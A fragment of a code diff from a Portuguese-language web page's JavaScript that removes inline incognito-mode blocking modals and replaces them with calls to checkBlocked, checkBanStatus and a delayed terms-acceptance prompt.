-                document.getElementById('blockReason').parentElement.className = 'reason-box';
-                document.getElementById('blockDesc').textContent = 'O modo incógnito não é permitido por questões de segurança. Desative para acessar.';
-                document.getElementById('blockBtn').className = 'btn-block-action';
-                document.getElementById('blockBtn').innerHTML = '<i class="fas fa-sync-alt"></i> Tentar Novamente';
-                document.getElementById('blockBtn').onclick = () => window.location.reload();
-                modal.classList.add('active');
-                document.body.style.overflow = 'hidden';
-                return;
-            }
-
-            const isPrivate = await detectPrivateBrowsingBrowser();
-            if (isPrivate) {
-                const modal = document.getElementById('blockModal');
-                document.getElementById('blockTitle').textContent = '🔒 Navegador Anônimo!';
-                document.getElementById('blockIcon').textContent = '🕵️';
-                document.getElementById('blockReason').textContent = '🔒 Navegador Anônimo/Incógnito Detectado';
-                document.getElementById('blockReason').parentElement.className = 'reason-box';
-                document.getElementById('blockDesc').textContent = 'Navegadores anônimos não são permitidos por questões de segurança. Desative para acessar.';
-                document.getElementById('blockBtn').className = 'btn-block-action';
-                document.getElementById('blockBtn').innerHTML = '<i class="fas fa-sync-alt"></i> Tentar Novamente';
-                document.getElementById('blockBtn').onclick = () => window.location.reload();
-                modal.classList.add('active');
-                document.body.style.overflow = 'hidden';
-                return;
-            }
+            const blocked = await checkBlocked();
+            if (blocked) return;
 
             const banned = await checkBanStatus();
             if (banned) return;
 
-            checkDetection();
+            checkTerms();
             restoreBlock();
-            setTimeout(checkTerms, 800);
+
+            // Checa termos no início
+            setTimeout(() => {
+                if (!termsAccepted && !isUserBanned) openTerms();
+            }, 1500);
         }
 
         if (document.readyState === 'loading') {
